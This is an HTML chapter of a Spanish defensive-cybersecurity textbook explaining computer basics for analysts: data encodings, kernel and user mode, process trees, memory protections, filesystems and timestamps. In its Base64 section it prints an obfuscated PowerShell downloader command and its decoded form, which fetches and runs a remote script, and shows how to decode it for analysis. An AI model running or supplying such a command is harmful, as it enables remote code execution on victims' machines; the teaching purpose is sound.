@@ -1,0 +1,723 @@
+<!DOCTYPE html>
+<html lang="es" data-tema="claro">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Capítulo 2. Cómo funciona un ordenador (visto por un defensor) · Ciberseguridad defensiva: de cero a experto</title>
+<meta name="description" content="Ciberseguridad defensiva: de cero a experto: libro profesional y gratuito de ciberseguridad defensiva (Blue Team).">
+<link rel="icon" href="data:image/svg+xml,<svg xmlns=%22http://www.w3.org/2000/svg%22 viewBox=%220 0 100 100%22><text y=%22.9em%22 font-size=%2290%22>🛡️</text></svg>">
+<script src="../assets/js/tema.js"></script>
+<link rel="stylesheet" href="../assets/estilo.css">
+
+</head>
+<body>
+<div class="progreso"></div>
+
+<a class="saltar" href="#contenido">Saltar al contenido</a>
+<header class="barra">
+  <button class="btn-menu" aria-label="Abrir índice" onclick="document.querySelector('.indice')?.classList.toggle('abierto')">☰</button>
+  <a class="marca" href="../index.html"><span class="escudo">🛡️</span><span class="nombre-largo">Ciberseguridad defensiva</span></a>
+  <nav aria-label="Principal">
+    <a href="../index.html">Inicio</a>
+    <a href="../libro/index.html" class="activo">Libro</a>
+    <a href="../videos.html">Vídeos</a>
+    <a href="../interactivos.html">Interactivos</a>
+    <a href="../practica.html">Ponte a prueba</a>
+  </nav>
+  <button class="btn-tema" type="button">🌙 Oscuro</button>
+</header>
+<div class="libro">
+  <aside class="indice" aria-label="Índice del libro"><h4>Introducción</h4><a href="00-prologo.html">Prólogo: cómo usar este libro</a><h4>Parte I — Fundamentos</h4><a href="01-ciberseguridad-defensiva.html">1. Qué es la ciberseguridad defensiva</a><a href="02-como-funciona-un-ordenador.html" class="activo" aria-current="page">2. Cómo funciona un ordenador (visto por un defensor)</a><a href="03-redes-desde-cero.html">3. Redes desde cero</a><a href="04-criptografia.html">4. Criptografía práctica</a><a href="05-amenazas-y-marcos.html">5. Amenazas, atacantes y marcos de referencia</a><a href="06-laboratorio.html">6. Tu laboratorio de prácticas</a><h4>Parte II — Sistemas</h4><a href="07-linux-para-defensores.html">7. Linux para defensores</a><a href="08-bastionado-linux.html">8. Bastionado y monitorización de Linux</a><a href="09-windows-para-defensores.html">9. Windows para defensores</a><a href="10-bastionado-windows.html">10. Bastionado de Windows</a><a href="11-active-directory-fundamentos.html">11. Active Directory: fundamentos</a><a href="12-active-directory-ataques-defensa.html">12. Active Directory: ataques y defensa</a><h4>Parte III — Redes y telecomunicaciones</h4><a href="13-arquitectura-red-segura.html">13. Arquitectura de red segura</a><a href="14-monitorizacion-red.html">14. Monitorización de red: tcpdump, Wireshark, Zeek y Suricata</a><a href="15-wifi-vpn-acceso-remoto.html">15. Wi-Fi, VPN y acceso remoto</a><a href="16-telecomunicaciones.html">16. Telecomunicaciones: operadores, VoIP, móvil, BGP, DNS y OT</a><a href="17-web-correo-phishing.html">17. Seguridad web, correo electrónico y phishing</a><h4>Parte IV — Cloud</h4><a href="18-fundamentos-cloud.html">18. Fundamentos de seguridad en la nube</a><a href="19-aws.html">19. Seguridad en AWS</a><a href="20-azure-entra-id.html">20. Azure y Microsoft Entra ID</a><a href="21-microsoft-365.html">21. Microsoft 365: Exchange Online, SharePoint, OneDrive y Teams</a><a href="22-gcp-kubernetes-devsecops.html">22. Google Cloud, contenedores, Kubernetes y DevSecOps</a><h4>Parte V — Inteligencia artificial</h4><a href="23-seguridad-ia-llm.html">23. Seguridad de la inteligencia artificial y los LLM</a><a href="24-ia-para-defensores.html">24. La IA al servicio del defensor: Claude, GPT y compañía</a><h4>Parte VI — Operaciones de seguridad</h4><a href="25-logs-siem.html">25. Logs y SIEM: recoger, normalizar, consultar</a><a href="26-ingenieria-deteccion.html">26. Ingeniería de detección: Sigma, detection-as-code y cobertura ATT&amp;CK</a><a href="27-edr-xdr.html">27. EDR, XDR y protección del endpoint</a><a href="28-respuesta-incidentes.html">28. Respuesta a incidentes y operación del SOC</a><a href="29-forense-digital.html">29. Análisis forense digital</a><a href="30-threat-hunting-cti.html">30. Threat hunting e inteligencia de amenazas (CTI)</a><a href="31-analisis-malware.html">31. Análisis de malware para defensores</a><a href="32-gestion-vulnerabilidades.html">32. Gestión de vulnerabilidades y exposición</a><h4>Parte VII — Gobierno y resiliencia</h4><a href="33-identidad-zero-trust-pam.html">33. Identidad, Zero Trust y gestión de accesos privilegiados (PAM)</a><a href="34-backup-ransomware-continuidad.html">34. Copias de seguridad, ransomware y continuidad de negocio</a><a href="35-grc-cumplimiento.html">35. Gobierno, riesgo y cumplimiento (GRC)</a><h4>Parte VIII — Carrera</h4><a href="36-carrera-certificaciones.html">36. Carrera profesional y certificaciones</a><a href="37-proyectos-integradores.html">37. Proyectos integradores: del laboratorio al mundo real</a><h4>Apéndices</h4><a href="A-chuleta-comandos.html">A. Chuleta de comandos del defensor</a><a href="B-event-ids.html">B. Event IDs y fuentes de registro clave</a><a href="C-puertos-protocolos.html">C. Puertos y protocolos</a><a href="D-glosario.html">D. Glosario</a><a href="E-recursos.html">E. Recursos y bibliografía</a></aside>
+  <main class="contenido" id="contenido">
+    <div class="chip">Parte I — Fundamentos</div>
+    <h1 id="capitulo-2-como-funciona-un-ordenador-visto-por-un-defensor">Capítulo 2. Cómo funciona un ordenador (visto por un defensor)</h1><div class="complemento">
+    
+    <a class="btn secundario" href="../practica.html#02-como-funciona-un-ordenador">🧠 Tarjetas de repaso (7)</a>
+  </div>
+<p class="meta"><strong>Nivel:</strong> 🟢 Principiante · <strong>Tiempo estimado:</strong> 4 horas · <strong>Certificaciones relacionadas:</strong> CompTIA ITF+ / A+, ISC2 CC, Security+</p>
+<h2 id="lo-que-aprenderas">Lo que aprenderás</h2>
+<ul>
+<li>Las piezas de un ordenador y qué papel juegan en la seguridad.</li>
+<li><strong>Binario, hexadecimal, ASCII, UTF-8 y Base64</strong>: los «idiomas» en que verás los datos cuando investigues.</li>
+<li>Qué es un <strong>sistema operativo</strong>, el <strong>kernel</strong>, el modo usuario y el modo núcleo.</li>
+<li><strong>Procesos, hilos, memoria, servicios</strong> y por qué el malware se esconde en ellos.</li>
+<li><strong>Sistemas de ficheros</strong>, permisos y <strong>metadatos</strong> (las huellas que deja todo).</li>
+<li>El <strong>arranque</strong> del equipo (BIOS/UEFI, Secure Boot, TPM) y por qué es un objetivo de ataque.</li>
+<li><strong>Virtualización y contenedores</strong>.</li>
+</ul>
+<hr>
+<h2 id="21-las-piezas-el-ordenador-como-una-cocina">2.1 Las piezas: el ordenador como una cocina</h2>
+<blockquote class="analogia">
+<p>💡 <strong>Analogía de la cocina de un restaurante.</strong></p>
+<ul>
+<li>La <strong>CPU</strong> es el cocinero: ejecuta las recetas (instrucciones) a toda velocidad.</li>
+<li>La <strong>memoria RAM</strong> es la encimera: ahí se pone lo que se está usando <em>ahora</em>. Es rápida, pero cuando se apaga el fogón (el equipo) se limpia.</li>
+<li>El <strong>disco</strong> (SSD/HDD) es la despensa: guarda todo de forma permanente, pero ir a buscar algo es más lento.</li>
+<li>El <strong>sistema operativo</strong> es el jefe de cocina: decide qué cocinero hace qué, quién usa la encimera y quién entra en la despensa.</li>
+<li>Los <strong>programas</strong> son las recetas.</li>
+<li>La <strong>tarjeta de red</strong> es la ventanilla por la que entran pedidos y salen platos.</li>
+</ul>
+</blockquote>
+<div class="tabla"><table>
+<thead>
+<tr>
+<th>Componente</th>
+<th>Función</th>
+<th>Relevancia para seguridad</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><strong>CPU</strong></td>
+<td>Ejecuta instrucciones</td>
+<td>Vulnerabilidades de hardware (Spectre, Meltdown); extensiones de seguridad (NX, SGX, virtualización)</td>
+</tr>
+<tr>
+<td><strong>RAM</strong></td>
+<td>Memoria de trabajo volátil</td>
+<td>Ahí viven contraseñas descifradas, claves, malware «sin fichero». <strong>El forense de memoria</strong> (cap. 29) la analiza</td>
+</tr>
+<tr>
+<td><strong>Disco</strong></td>
+<td>Almacenamiento persistente</td>
+<td>Ficheros, logs, artefactos forenses; cifrado de disco (BitLocker, LUKS)</td>
+</tr>
+<tr>
+<td><strong>Placa base / firmware</strong></td>
+<td>BIOS/UEFI, arranque</td>
+<td>Bootkits, ataques al firmware; Secure Boot</td>
+</tr>
+<tr>
+<td><strong>TPM</strong></td>
+<td>Chip criptográfico</td>
+<td>Guarda claves de forma segura (BitLocker, Windows Hello, arranque medido)</td>
+</tr>
+<tr>
+<td><strong>Tarjeta de red (NIC)</strong></td>
+<td>Comunicación</td>
+<td>Todo el tráfico entra y sale por aquí: monitorización de red</td>
+</tr>
+<tr>
+<td><strong>Periféricos (USB…)</strong></td>
+<td>Entrada/salida</td>
+<td>Memorias USB con malware, <em>BadUSB</em>, exfiltración</td>
+</tr>
+</tbody></table></div>
+<hr>
+<h2 id="22-como-representa-la-informacion-un-ordenador">2.2 Cómo representa la información un ordenador</h2>
+<p>Un ordenador solo entiende <strong>dos estados</strong>: hay corriente o no hay corriente, <strong>1</strong> o <strong>0</strong>. Cada uno es un <strong>bit</strong>. Ocho bits forman un <strong>byte</strong>.</p>
+<h3 id="binario-y-decimal">Binario y decimal</h3>
+<p>En decimal usamos diez cifras (0–9) y cada posición vale diez veces más que la anterior. En binario solo hay dos (0 y 1) y cada posición vale el <strong>doble</strong>:</p>
+<div class="tabla"><table>
+<thead>
+<tr>
+<th>Posición</th>
+<th>7</th>
+<th>6</th>
+<th>5</th>
+<th>4</th>
+<th>3</th>
+<th>2</th>
+<th>1</th>
+<th>0</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>Valor</td>
+<td>128</td>
+<td>64</td>
+<td>32</td>
+<td>16</td>
+<td>8</td>
+<td>4</td>
+<td>2</td>
+<td>1</td>
+</tr>
+<tr>
+<td>Ejemplo: 11000000</td>
+<td>1</td>
+<td>1</td>
+<td>0</td>
+<td>0</td>
+<td>0</td>
+<td>0</td>
+<td>0</td>
+<td>0</td>
+</tr>
+</tbody></table></div>
+<p><code>11000000</code> = 128 + 64 = <strong>192</strong>. Este número te sonará: es el primer byte de las IPs <code>192.168.x.x</code>. En el capítulo 3 lo usaremos para calcular subredes.</p>
+<h3 id="hexadecimal">Hexadecimal</h3>
+<p>Escribir binario es incómodo, así que se usa <strong>hexadecimal</strong> (base 16): cifras <code>0-9</code> y letras <code>A-F</code> (A=10 … F=15). Cada cifra hexadecimal equivale <strong>exactamente a 4 bits</strong>, así que un byte son siempre <strong>dos cifras hex</strong>.</p>
+<div class="tabla"><table>
+<thead>
+<tr>
+<th>Decimal</th>
+<th>Binario</th>
+<th>Hex</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>0</td>
+<td>0000 0000</td>
+<td>00</td>
+</tr>
+<tr>
+<td>10</td>
+<td>0000 1010</td>
+<td>0A</td>
+</tr>
+<tr>
+<td>15</td>
+<td>0000 1111</td>
+<td>0F</td>
+</tr>
+<tr>
+<td>16</td>
+<td>0001 0000</td>
+<td>10</td>
+</tr>
+<tr>
+<td>127</td>
+<td>0111 1111</td>
+<td>7F</td>
+</tr>
+<tr>
+<td>192</td>
+<td>1100 0000</td>
+<td>C0</td>
+</tr>
+<tr>
+<td>255</td>
+<td>1111 1111</td>
+<td>FF</td>
+</tr>
+</tbody></table></div>
+<p>Verás hexadecimal constantemente: en <strong>hashes</strong> (<code>e3b0c442…</code>), <strong>direcciones MAC</strong> (<code>00:1A:2B:3C:4D:5E</code>), direcciones <strong>IPv6</strong>, volcados de memoria y análisis de ficheros.</p>
+<blockquote class="analogia">
+<p>💡 <strong>Truco.</strong> La calculadora de Windows (modo <em>Programador</em>) y el comando <code>printf</code> en Linux convierten entre bases:</p>
+<pre><code class="hljs lang-bash">$ <span class="hljs-built_in">printf</span> <span class="hljs-string">&#x27;%d\n&#x27;</span> 0xC0      <span class="hljs-comment"># hex → decimal: 192</span>
+$ <span class="hljs-built_in">printf</span> <span class="hljs-string">&#x27;%x\n&#x27;</span> 255       <span class="hljs-comment"># decimal → hex: ff</span>
+$ <span class="hljs-built_in">echo</span> <span class="hljs-string">&quot;obase=2; 192&quot;</span> | bc   <span class="hljs-comment"># decimal → binario: 11000000</span></code></pre>
+</blockquote>
+<h3 id="texto-ascii-y-utf-8">Texto: ASCII y UTF-8</h3>
+<p>Para guardar texto, a cada carácter se le asigna un número. <strong>ASCII</strong> (1963) usa 7 bits: <code>A</code> = 65 = <code>0x41</code>, <code>a</code> = 97 = <code>0x61</code>, <code>0</code> = 48 = <code>0x30</code>, espacio = 32 = <code>0x20</code>. <strong>UTF-8</strong> amplía ASCII para representar cualquier idioma (la <code>ñ</code> ocupa dos bytes: <code>C3 B1</code>) y es la codificación dominante en Internet. Windows usa internamente <strong>UTF-16LE</strong> (cada carácter ASCII ocupa 2 bytes: <code>A</code> = <code>41 00</code>), lo cual es importante cuando busques cadenas en memoria o en comandos PowerShell codificados.</p>
+<h3 id="base64-la-codificacion-favorita-de-los-atacantes-y-de-todo-el-mundo">Base64: la codificación favorita de los atacantes (y de todo el mundo)</h3>
+<p><strong>Base64</strong> convierte cualquier dato binario en texto usando 64 caracteres seguros (<code>A–Z</code>, <code>a–z</code>, <code>0–9</code>, <code>+</code>, <code>/</code>, y <code>=</code> como relleno). Se usa legítimamente para adjuntos de correo, certificados, tokens web (JWT)… y <strong>los atacantes la usan para ocultar comandos</strong>.</p>
+<blockquote class="aviso">
+<p>⚠️ <strong>Cuidado.</strong> Base64 <strong>no es cifrado</strong>: cualquiera lo decodifica sin clave. Es como escribir un mensaje en otro alfabeto: oculta a simple vista, pero no protege.</p>
+</blockquote>
+<p>Un ejemplo clásico que verás en alertas del EDR:</p>
+<pre><code class="hljs lang-powershell">powershell.exe <span class="hljs-literal">-NoP</span> <span class="hljs-literal">-W</span> <span class="hljs-keyword">Hidden</span> <span class="hljs-literal">-enc</span> SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AMgAwADMALgAwAC4AMQAxADMALgA3ADcALwBhAC4AcABzADEAJwApAA==</code></pre>
+<p>Para ver qué hace, decodificamos (recuerda: PowerShell <code>-enc</code> usa UTF-16LE):</p>
+<pre><code class="hljs lang-bash">$ <span class="hljs-built_in">echo</span> <span class="hljs-string">&#x27;SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AMgAwADMALgAwAC4AMQAxADMALgA3ADcALwBhAC4AcABzADEAJwApAA==&#x27;</span> | <span class="hljs-built_in">base64</span> -d | iconv -f UTF-16LE -t UTF-8
+IEX (New-Object Net.WebClient).DownloadString(<span class="hljs-string">&#x27;http://203.0.113.77/a.ps1&#x27;</span>)</code></pre>
+<figure><img src="capturas/base64-powershell.svg" alt="Decodificando un comando PowerShell ofuscado" loading="lazy"><figcaption class="pie">Decodificando un comando PowerShell ofuscado</figcaption></figure>
+<p>Traducción: «descarga un script de esa IP y ejecútalo en memoria (<code>IEX</code> = <code>Invoke-Expression</code>)». Es el patrón típico de un <em>downloader</em>. Acabas de hacer tu primer análisis de un indicador de ataque.</p>
+<blockquote class="practica">
+<p>🧪 <strong>Práctica 2.1.</strong> La herramienta web <strong>CyberChef</strong> (<a href="https://gchq.github.io/CyberChef">https://gchq.github.io/CyberChef</a>), creada por el GCHQ británico, es la «navaja suiza» del analista. Pega la cadena anterior, añade las recetas <em>From Base64</em> y <em>Decode text (UTF-16LE)</em> y verás el resultado. Descárgala y úsala <strong>en local</strong> cuando trabajes con datos reales de la empresa (no pegues datos sensibles en webs de terceros).</p>
+</blockquote>
+<h3 id="numeros-magicos-como-saber-que-es-realmente-un-fichero">Números mágicos: cómo saber qué es realmente un fichero</h3>
+<p>La extensión de un fichero (<code>.pdf</code>, <code>.jpg</code>) es solo una etiqueta que cualquiera puede cambiar. Lo que identifica de verdad el tipo es su <strong>cabecera</strong> o <em>magic number</em>: los primeros bytes.</p>
+<div class="tabla"><table>
+<thead>
+<tr>
+<th>Tipo</th>
+<th>Primeros bytes (hex)</th>
+<th>En texto</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>Ejecutable de Windows (PE: <code>.exe</code>, <code>.dll</code>)</td>
+<td><code>4D 5A</code></td>
+<td><code>MZ</code></td>
+</tr>
+<tr>
+<td>Ejecutable de Linux (ELF)</td>
+<td><code>7F 45 4C 46</code></td>
+<td><code>.ELF</code></td>
+</tr>
+<tr>
+<td>PDF</td>
+<td><code>25 50 44 46</code></td>
+<td><code>%PDF</code></td>
+</tr>
+<tr>
+<td>ZIP (y <code>.docx</code>, <code>.xlsx</code>, <code>.jar</code>, <code>.apk</code>)</td>
+<td><code>50 4B 03 04</code></td>
+<td><code>PK..</code></td>
+</tr>
+<tr>
+<td>PNG</td>
+<td><code>89 50 4E 47</code></td>
+<td><code>.PNG</code></td>
+</tr>
+<tr>
+<td>JPEG</td>
+<td><code>FF D8 FF</code></td>
+<td></td>
+</tr>
+<tr>
+<td>Documento Office antiguo (<code>.doc</code>, <code>.xls</code>)</td>
+<td><code>D0 CF 11 E0</code></td>
+<td></td>
+</tr>
+<tr>
+<td>Script</td>
+<td><code>23 21</code></td>
+<td><code>#!</code></td>
+</tr>
+</tbody></table></div>
+<pre><code class="hljs lang-bash">$ file factura.pdf
+factura.pdf: PE32+ executable (GUI) x86-64, <span class="hljs-keyword">for</span> MS Windows
+$ xxd factura.pdf | <span class="hljs-built_in">head</span> -3</code></pre>
+<figure><img src="capturas/xxd-falso-pdf.svg" alt="Un falso PDF que en realidad es un ejecutable" loading="lazy"><figcaption class="pie">Un falso PDF que en realidad es un ejecutable</figcaption></figure>
+<blockquote class="deteccion">
+<p>🔍 <strong>Detección.</strong> Un fichero cuya extensión no coincide con su cabecera (un «PDF» que empieza por <code>MZ</code>) es una señal de alarma clarísima. Muchas pasarelas de correo y EDR lo comprueban automáticamente.</p>
+</blockquote>
+<hr>
+<h2 id="23-el-sistema-operativo">2.3 El sistema operativo</h2>
+<p>El <strong>sistema operativo (SO)</strong> es el software que gestiona el hardware y ofrece servicios a los programas. Los más importantes para ti: <strong>Windows</strong> (escritorio y Windows Server), <strong>Linux</strong> (servidores, nube, dispositivos), <strong>macOS</strong>, <strong>Android</strong> e <strong>iOS</strong>.</p>
+<h3 id="kernel-y-modo-usuario">Kernel y modo usuario</h3>
+<p>La CPU tiene <strong>niveles de privilegio</strong> (anillos). Simplificando:</p>
+<ul>
+<li><strong>Modo núcleo (kernel mode, ring 0):</strong> el corazón del SO. Acceso total al hardware y a toda la memoria. Aquí viven el kernel y los <strong>drivers</strong>.</li>
+<li><strong>Modo usuario (user mode, ring 3):</strong> donde se ejecutan los programas normales. No pueden tocar el hardware directamente; tienen que <strong>pedírselo</strong> al kernel mediante <strong>llamadas al sistema</strong> (<em>syscalls</em>).</li>
+</ul>
+<pre class="mermaid">flowchart TB
+    subgraph U["Modo usuario (ring 3)"]
+        A[Navegador] 
+        B[Word]
+        C[Malware 😈]
+    end
+    subgraph K["Modo núcleo (ring 0)"]
+        KR[Kernel&lt;br/&gt;gestión de memoria, procesos, ficheros, red]
+        D[Drivers]
+    end
+    HW[(Hardware&lt;br/&gt;CPU · RAM · disco · red)]
+    A -- syscall --&gt; KR
+    B -- syscall --&gt; KR
+    C -- syscall --&gt; KR
+    KR --&gt; D --&gt; HW</pre>
+<blockquote class="analogia">
+<p>💡 <strong>Analogía.</strong> El modo usuario son los clientes de un banco: pueden pedir cosas en la ventanilla, pero no entrar a la cámara acorazada. El kernel es el personal del banco con llave de la cámara. Un <strong>rootkit</strong> de kernel es un atracador que ha conseguido uniforme y llaves de empleado: puede mentir a todos (ocultar ficheros, procesos, conexiones).</p>
+</blockquote>
+<p>Por eso:</p>
+<ul>
+<li>Los <strong>drivers maliciosos o vulnerables</strong> son tan peligrosos (técnica BYOVD, <em>Bring Your Own Vulnerable Driver</em>, usada por ransomware para desactivar EDR).</li>
+<li>Los <strong>EDR modernos</strong> tienen componentes en el kernel para ver lo que hacen los procesos.</li>
+<li>Las llamadas al sistema son una fuente de telemetría excelente (Sysmon en Windows, auditd/eBPF en Linux).</li>
+</ul>
+<hr>
+<h2 id="24-procesos-hilos-y-servicios">2.4 Procesos, hilos y servicios</h2>
+<p>Un <strong>programa</strong> es un fichero en disco (una receta). Un <strong>proceso</strong> es ese programa <strong>en ejecución</strong> (el plato cocinándose), con su propia memoria, sus permisos (los del usuario que lo lanzó) y un identificador único, el <strong>PID</strong>.</p>
+<p>Cada proceso tiene un <strong>proceso padre</strong> que lo creó. Esto forma un <strong>árbol de procesos</strong>, que es una de las herramientas más poderosas del analista.</p>
+<pre class="mermaid">flowchart TD
+    E[explorer.exe&lt;br/&gt;escritorio del usuario] --&gt; O[outlook.exe]
+    O --&gt; W[winword.exe&lt;br/&gt;abre el adjunto]
+    W --&gt; P[powershell.exe -enc ...]
+    P --&gt; R[rundll32.exe malware.dll]
+    style W fill:#fde68a
+    style P fill:#fca5a5
+    style R fill:#f87171</pre>
+<blockquote class="deteccion">
+<p>🔍 <strong>Detección.</strong> ¿Por qué un documento de Word (<code>winword.exe</code>) iba a lanzar PowerShell? Ningún usuario normal hace eso. Esta <strong>relación padre-hijo anómala</strong> es uno de los indicadores más clásicos de un adjunto malicioso con macros. Las reglas de <strong>Attack Surface Reduction</strong> de Microsoft Defender bloquean precisamente esto (cap. 10).</p>
+</blockquote>
+<div class="tabla"><table>
+<thead>
+<tr>
+<th>Concepto</th>
+<th>Qué es</th>
+<th>Comandos para verlo</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><strong>Proceso</strong></td>
+<td>Programa en ejecución con PID</td>
+<td>Linux: <code>ps aux</code>, <code>top</code>, <code>htop</code>, <code>pstree -p</code> · Windows: Administrador de tareas, <code>tasklist</code>, <code>Get-Process</code></td>
+</tr>
+<tr>
+<td><strong>Hilo</strong> (<em>thread</em>)</td>
+<td>Unidad de ejecución dentro de un proceso</td>
+<td><code>ps -eLf</code> · Process Explorer</td>
+</tr>
+<tr>
+<td><strong>Servicio / demonio</strong></td>
+<td>Proceso que corre en segundo plano, normalmente al arrancar</td>
+<td>Linux: <code>systemctl list-units --type=service</code> · Windows: <code>services.msc</code>, <code>Get-Service</code></td>
+</tr>
+<tr>
+<td><strong>Tarea programada</strong></td>
+<td>Programa que se ejecuta en un momento dado</td>
+<td>Linux: <code>crontab -l</code>, <code>systemctl list-timers</code> · Windows: <code>schtasks /query</code>, <code>Get-ScheduledTask</code></td>
+</tr>
+</tbody></table></div>
+<blockquote class="aviso">
+<p>⚠️ <strong>Cuidado.</strong> Servicios, tareas programadas, claves de registro <em>Run</em> y crons son los mecanismos de <strong>persistencia</strong> favoritos de los atacantes: así sobreviven a un reinicio. En cualquier investigación los revisarás.</p>
+</blockquote>
+<h3 id="ver-procesos-en-linux-y-en-windows">Ver procesos en Linux y en Windows</h3>
+<pre><code class="hljs lang-bash">$ ps -eo pid,ppid,user,cmd --forest | <span class="hljs-built_in">head</span> -20
+$ pstree -p -a</code></pre>
+<pre><code class="hljs lang-powershell"><span class="hljs-built_in">PS</span> C:\&gt; <span class="hljs-built_in">Get-CimInstance</span> Win32_Process | <span class="hljs-built_in">Select-Object</span> ProcessId,ParentProcessId,Name,CommandLine | <span class="hljs-built_in">Format-Table</span> <span class="hljs-literal">-AutoSize</span></code></pre>
+<figure><img src="capturas/ps-forest.svg" alt="Árbol de procesos en Linux" loading="lazy"><figcaption class="pie">Árbol de procesos en Linux</figcaption></figure>
+<h3 id="la-memoria-de-un-proceso">La memoria de un proceso</h3>
+<p>Cada proceso cree tener toda la memoria para él (<strong>memoria virtual</strong>); el SO traduce esas direcciones a la RAM real. Dentro hay zonas: código, datos, <strong>pila</strong> (<em>stack</em>) y <strong>montón</strong> (<em>heap</em>). Los famosos <strong>desbordamientos de búfer</strong> (<em>buffer overflows</em>) consisten en escribir más datos de los que caben en una zona para sobrescribir otras y desviar la ejecución.</p>
+<p>Las defensas modernas contra eso:</p>
+<div class="tabla"><table>
+<thead>
+<tr>
+<th>Defensa</th>
+<th>Qué hace</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><strong>DEP / NX</strong></td>
+<td>Marca zonas de datos como <strong>no ejecutables</strong></td>
+</tr>
+<tr>
+<td><strong>ASLR</strong></td>
+<td>Coloca el código y los datos en <strong>direcciones aleatorias</strong> en cada ejecución</td>
+</tr>
+<tr>
+<td><strong>Stack canaries</strong></td>
+<td>Pone un valor «trampa» antes de la dirección de retorno; si cambia, el programa aborta</td>
+</tr>
+<tr>
+<td><strong>CFG / CET</strong></td>
+<td>Controlan que los saltos de ejecución vayan solo a destinos válidos</td>
+</tr>
+</tbody></table></div>
+<p>No necesitas saber explotar estas vulnerabilidades, pero sí saber que existen estas protecciones y comprobar que están activas (por ejemplo, con <em>Exploit Protection</em> de Windows, cap. 10).</p>
+<h3 id="malware-sin-fichero-fileless">Malware «sin fichero» (<em>fileless</em>)</h3>
+<p>Algunos ataques <strong>nunca escriben un ejecutable en disco</strong>: viven solo en memoria (como el ejemplo de <code>IEX ... DownloadString</code> anterior) o usan herramientas legítimas del sistema (<strong>LOLBins</strong>, <em>Living Off the Land Binaries</em>: <code>powershell</code>, <code>certutil</code>, <code>mshta</code>, <code>rundll32</code>, <code>wmic</code>…). Por eso el antivirus tradicional basado en ficheros ya no es suficiente y necesitamos <strong>EDR</strong> y <strong>forense de memoria</strong>.</p>
+<hr>
+<h2 id="25-ficheros-sistemas-de-ficheros-y-metadatos">2.5 Ficheros, sistemas de ficheros y metadatos</h2>
+<p>Un <strong>sistema de ficheros</strong> organiza los datos del disco en ficheros y carpetas.</p>
+<div class="tabla"><table>
+<thead>
+<tr>
+<th>Sistema</th>
+<th>Usado en</th>
+<th>Características de seguridad</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><strong>NTFS</strong></td>
+<td>Windows</td>
+<td>Permisos ACL, cifrado EFS, <strong>flujos alternativos de datos (ADS)</strong>, diario <code>$UsnJrnl</code>, tabla <code>$MFT</code> (oro forense)</td>
+</tr>
+<tr>
+<td><strong>ext4</strong></td>
+<td>Linux</td>
+<td>Permisos Unix, atributos (<code>chattr +i</code>), diario</td>
+</tr>
+<tr>
+<td><strong>XFS / Btrfs</strong></td>
+<td>Linux (servidores)</td>
+<td>Instantáneas (Btrfs), cuotas</td>
+</tr>
+<tr>
+<td><strong>APFS</strong></td>
+<td>macOS / iOS</td>
+<td>Cifrado nativo, instantáneas</td>
+</tr>
+<tr>
+<td><strong>FAT32 / exFAT</strong></td>
+<td>USB, tarjetas SD</td>
+<td><strong>Sin permisos</strong>: cualquiera lee todo</td>
+</tr>
+</tbody></table></div>
+<h3 id="metadatos-y-marcas-de-tiempo-macb">Metadatos y marcas de tiempo (MACB)</h3>
+<p>Cada fichero guarda, además de su contenido, información sobre sí mismo: propietario, tamaño, permisos y <strong>marcas de tiempo</strong>. En forense se habla de <strong>MACB</strong>:</p>
+<div class="tabla"><table>
+<thead>
+<tr>
+<th>Letra</th>
+<th>Significado</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><strong>M</strong> – Modified</td>
+<td>Última modificación del contenido</td>
+</tr>
+<tr>
+<td><strong>A</strong> – Accessed</td>
+<td>Último acceso (lectura) — a menudo desactivado o impreciso por rendimiento</td>
+</tr>
+<tr>
+<td><strong>C</strong> – Changed</td>
+<td>Cambio de metadatos (Linux: <code>ctime</code>) / en NTFS, cambio de la entrada MFT</td>
+</tr>
+<tr>
+<td><strong>B</strong> – Born</td>
+<td>Creación (<em>birth</em>)</td>
+</tr>
+</tbody></table></div>
+<pre><code class="hljs lang-bash">$ <span class="hljs-built_in">stat</span> /etc/passwd</code></pre>
+<blockquote class="aviso">
+<p>⚠️ <strong>Cuidado.</strong> Los atacantes modifican las marcas de tiempo para despistar (<strong>timestomping</strong>). En NTFS, la <code>$MFT</code> guarda dos juegos de marcas (<code>$STANDARD_INFORMATION</code> y <code>$FILE_NAME</code>); si no cuadran, sospecha. Lo veremos en el capítulo 29.</p>
+</blockquote>
+<h3 id="flujos-alternativos-de-datos-ads-y-la-marca-de-la-web">Flujos alternativos de datos (ADS) y la «Marca de la Web»</h3>
+<p>NTFS permite que un fichero tenga varios «flujos» de datos ocultos. Windows usa uno, llamado <code>Zone.Identifier</code>, para marcar los ficheros <strong>descargados de Internet</strong> (<em>Mark of the Web</em>, MOTW). Gracias a esa marca, Office abre los documentos en <em>Vista protegida</em> y SmartScreen avisa.</p>
+<pre><code class="hljs lang-powershell"><span class="hljs-built_in">PS</span> C:\Users\ana\Downloads&gt; <span class="hljs-built_in">Get-Content</span> .\factura.docm <span class="hljs-literal">-Stream</span> Zone.Identifier
+[<span class="hljs-type">ZoneTransfer</span>]
+ZoneId=<span class="hljs-number">3</span>
+ReferrerUrl=https://correo.ejemplo.com/
+HostUrl=https://descargas.ejemplo.net/factura.docm</code></pre>
+<p><code>ZoneId=3</code> significa «Internet». Por eso muchos atacantes envían el malware dentro de ficheros <strong>ISO, IMG o VHD</strong>: al montarlos, los ficheros de dentro históricamente no heredaban la marca. Microsoft lo ha ido corrigiendo, pero es un ejemplo perfecto del juego del gato y el ratón.</p>
+<hr>
+<h2 id="26-usuarios-permisos-y-privilegios">2.6 Usuarios, permisos y privilegios</h2>
